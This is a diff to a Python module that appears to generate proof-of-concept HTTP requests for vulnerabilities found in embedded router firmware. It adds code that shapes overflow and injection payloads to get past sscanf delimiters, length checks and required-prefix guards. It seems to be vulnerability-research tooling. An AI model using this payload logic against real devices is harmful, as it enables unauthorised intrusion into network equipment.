@@ -74,6 +74,8 @@ _GUARD_HELPER_WORD_STOP = {
 _RE_GETVAR = re.compile(r'webs?GetVar\s*\(\s*[^,()]+,\s*"([^"]{2,32})"')
 _RE_GETVAL = re.compile(r'GetValue\s*\(\s*"([^"]{2,32})"')
 _RE_APMIB = re.compile(r'apmib_get\s*\(\s*[^,()]+,\s*"([^"]{2,32})"')
+_SENSITIVE_PAGE_FIELD = re.compile(
+    r'(pass|pwd|token|csrf|session|auth|captcha|nonce|secret)', re.I)
 
 
 def payloads(sink_category: str) -> list[str]:
@@ -119,7 +121,8 @@ def _delimited_guard(guard: str):
 
 
 def delimited_payloads(segments: int, separator: str = ".",
-                       *, lengths=None, exact_length=None) -> list[str]:
+                       *, lengths=None, exact_length=None,
+                       prefix: str = "") -> list[str]:
     """Build dot/other-delimited values with one long component per payload.
 
     A guard such as ``sscanf(s, "%[^.].%[^.].%[^.].%s", ...) == 4`` rejects
@@ -128,17 +131,20 @@ def delimited_payloads(segments: int, separator: str = ".",
     """
     count = max(2, min(int(segments or 2), 8))
     sep = str(separator or ".")[:1] or "."
+    pref = str(prefix or "")
     targets = ([int(exact_length)] if exact_length
                else list(lengths or (64, 200, 512, 1024, 2048)))
     letters = "ABCDEFGH"
     values = []
     for index, target in enumerate(targets):
+        if exact_length:
+            target = int(target) - len(pref)
         target = max(int(target), 2 * (count - 1) + 1)
         other = (count - 1) + (count - 1) * len(sep)
         long_len = max(1, target - other)
         parts = [letters[i % len(letters)] for i in range(count)]
         parts[index % count] = letters[index % len(letters)] * long_len
-        values.append(sep.join(parts))
+        values.append(pref + sep.join(parts))
     return values
 
 
@@ -162,6 +168,11 @@ def _benign_page_value(field: str) -> str:
 def guard_hints(chain: dict) -> dict:
     """从 guard 片段读出"处理器怎么拼命令"：单引号包裹？分号被截断？"""
     g = f"{chain.get('guard') or ''} {chain.get('via') or ''}"
+    sink = chain.get("sink")
+    sink_text = ""
+    if (isinstance(sink, dict)
+            and str(sink.get("api") or "").lower() == "sscanf"):
+        sink_text = " ".join(str(arg) for arg in sink.get("arguments") or [])
     lengths = [int(value) for value in re.findall(
         r'strlen\([^)]*\)\s*==\s*(\d+)', g)]
     helper_tokens = []
@@ -176,13 +187,68 @@ def guard_hints(chain: dict) -> dict:
                     continue
                 if low not in helper_tokens:
                     helper_tokens.append(low)
+    required_prefix = None
+    for match in re.finditer(
+            r"\*\s*[A-Za-z_][A-Za-z0-9_]*\s*==\s*"
+            r"(0x[0-9A-Fa-f]+|\d+|'[^']')", g):
+        raw = match.group(1)
+        try:
+            value = (int(raw, 16) if raw.lower().startswith("0x")
+                     else int(raw, 10)) if not raw.startswith("'") else raw[1]
+            char = raw[1] if raw.startswith("'") else chr(value)
+        except (TypeError, ValueError, OverflowError):
+            continue
+        if char and 32 <= ord(char) < 127:
+            required_prefix = char
+            break
     return {
         "single_quoted": bool(re.search(r"echo\s+'%s'|'[^']*%s[^']*'", g)),
         "semicolon_cut": bool(re.search(r"!=\s*';'|!=\s*\";\"", g)),
         "exact_length": lengths[0] if lengths and len(set(lengths)) == 1 else None,
-        "delimited": _delimited_guard(g),
+        "delimited": _delimited_guard(g) or _delimited_guard(sink_text),
+        "required_prefix": required_prefix,
         "helper_tokens": helper_tokens,
     }
+
+
+def sscanf_delimited(chain: dict) -> dict | None:
+    """Describe a sibling ``sscanf`` parse that shapes a later sink."""
+    sink = chain.get("sink")
+    if not isinstance(sink, dict):
+        return None
+    if str(sink.get("api") or "").lower() != "sscanf":
+        return None
+    args = [str(arg) for arg in sink.get("arguments") or []]
+    delimited = _delimited_guard(" ".join(args))
+    if not delimited:
+        return None
+    out = dict(delimited)
+    out["argument_offset"] = (
+        1 if args and re.search(r"\+\s*1\b", args[0]) else 0)
+    return out
+
+
+def sscanf_hints_by_function(chains) -> dict[str, dict]:
+    """Return a format hint for functions with one unambiguous sscanf shape."""
+    buckets: dict[str, dict[tuple, dict]] = {}
+    for chain in chains or []:
+        hint = sscanf_delimited(chain)
+        if not hint:
+            continue
+        sink = chain.get("sink")
+        if not isinstance(sink, dict):
+            continue
+        source = chain.get("source") or {}
+        address = (sink.get("function_address")
+                   or (source.get("location") or {}).get("function_address")
+                   or "")
+        if not address:
+            continue
+        key = (hint["format"], hint["separator"], hint["segments"],
+               hint.get("argument_offset", 0))
+        buckets.setdefault(str(address).lower(), {})[key] = hint
+    return {address: next(iter(by_key.values()))
+            for address, by_key in buckets.items() if len(by_key) == 1}
 
 
 def shell_payloads(cmd: str, hints: dict | None = None, prefix: str = "x") -> list[str]:
@@ -426,7 +492,8 @@ def guess_path(function: str, uri: str = "") -> str:
 
 
 def adapt_chain(chain: dict, function: str, address: str = "", page_params=None,
-                function_fields=None, page_fields=None) -> dict:
+                function_fields=None, page_fields=None,
+                sscanf_hint: dict | None = None) -> dict:
     """把 Study 链拍平成 fwmap poc.py 认识的形状。"""
     source = chain.get("source") or {}
     sink = chain.get("sink") or {}
@@ -445,6 +512,7 @@ def adapt_chain(chain: dict, function: str, address: str = "", page_params=None,
         "guard_bypass": chain.get("guard_bypass") or {},
         "function_fields": list(function_fields or []),
         "page_fields": list(page_fields or []),
+        "sscanf_hint": dict(sscanf_hint) if sscanf_hint else None,
     }
 
 
@@ -492,7 +560,8 @@ def build_requests(chain: dict, endpoint: dict | None = None,
     category = str(chain.get("sink_category") or "").lower()
     channel, header = channel_of(chain)
     hints = guard_hints(chain)
-    delimited = hints.get("delimited")
+    delimited = hints.get("delimited") or chain.get("sscanf_hint")
+    required_prefix = str(hints.get("required_prefix") or "")
     companion = {
         str(key): str(value)
         for key, value in (companion_fields or {}).items()
@@ -520,7 +589,10 @@ def build_requests(chain: dict, endpoint: dict | None = None,
             if (not field or low == param.lower() or low in known_sources
                     or any(str(key).lower() == low for key in companion)):
                 continue
-            if not any(token and token in low for token in helper_tokens):
+            if _SENSITIVE_PAGE_FIELD.search(low):
+                continue
+            if helper_tokens and not any(
+                    token and token in low for token in helper_tokens):
                 continue
             companion[field] = _benign_page_value(field)
     short_value = None
@@ -555,7 +627,8 @@ def build_requests(chain: dict, endpoint: dict | None = None,
         if isinstance(delimited, dict) and delimited.get("segments", 0) >= 2:
             values = delimited_payloads(
                 delimited["segments"], delimited["separator"],
-                exact_length=hints.get("exact_length"))
+                exact_length=hints.get("exact_length"),
+                prefix=required_prefix)
         else:
             values = payloads(category)
 
